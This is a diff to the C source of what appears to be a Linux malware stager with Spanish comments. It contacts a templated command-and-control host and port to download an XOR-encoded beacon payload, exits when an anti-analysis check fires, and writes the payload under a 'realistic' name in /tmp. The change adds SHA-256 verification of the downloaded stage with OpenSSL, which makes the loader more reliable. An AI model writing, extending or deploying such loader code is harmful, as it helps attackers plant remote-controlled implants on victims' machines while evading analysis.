@@ -11,13 +11,15 @@
 #include <netinet/in.h>
 #include <sys/syscall.h>
 #include <linux/limits.h>
-#include <signal.h> 
+#include <signal.h>
+#include <openssl/evp.h>
 // === CONFIGURACIÓN ===
 #define C2_HOST "{lhost}"
 #define C2_PORT {lport}
 #define C2_PATH "/s/beacon_linux.enc"
 #define XOR_KEY 0x33
 #define MAX_PAYLOAD_SIZE (64 * 1024 * 1024) // 64 MB
+#define STAGE_SHA256 "{stage_sha256}"
 
 // === SYSCALL WRAPPERS ===
 long sys_write(int fd, const void *buf, size_t count) {
@@ -275,6 +277,30 @@ unsigned char* download_payload(size_t* out_len) {
     return payload;
 }
 
+// === STAGE INTEGRITY ===
+static int verify_stage_sha256(const unsigned char* data, size_t len) {
+    unsigned char digest[32];
+    unsigned int digest_len = 0;
+    const char* expected = STAGE_SHA256;
+    if (strlen(expected) != 64) return 0;
+    EVP_MD_CTX* ctx = EVP_MD_CTX_new();
+    if (!ctx) return 0;
+    int ok = EVP_DigestInit_ex(ctx, EVP_sha256(), NULL) == 1
+             && EVP_DigestUpdate(ctx, data, len) == 1
+             && EVP_DigestFinal_ex(ctx, digest, &digest_len) == 1
+             && digest_len == 32;
+    EVP_MD_CTX_free(ctx);
+    if (!ok) return 0;
+    for (int i = 0; i < 32; i++) {
+        char hi = expected[i * 2], lo = expected[i * 2 + 1];
+        char hex_hi = (digest[i] >> 4) < 10 ? '0' + (digest[i] >> 4) : 'a' + (digest[i] >> 4) - 10;
+        char hex_lo = (digest[i] & 0xF) < 10 ? '0' + (digest[i] & 0xF) : 'a' + (digest[i] & 0xF) - 10;
+        if ((hi >= 'A' && hi <= 'F' ? hi - 'A' + 'a' : hi) != hex_hi) return 0;
+        if ((lo >= 'A' && lo <= 'F' ? lo - 'A' + 'a' : lo) != hex_lo) return 0;
+    }
+    return 1;
+}
+
 // === MAIN ===
 int main() {
     if (anti_analysis()) sys_exit(1);
@@ -290,6 +316,11 @@ int main() {
     if (raw_len <= 0) sys_exit(1);
 
     xor_data(raw_payload, raw_len);
+
+    if (!verify_stage_sha256(raw_payload, (size_t)raw_len)) {
+        free(raw_payload);
+        sys_exit(1);
+    }
 
     // Nombre realista
     char temp_dir[] = "/tmp/";
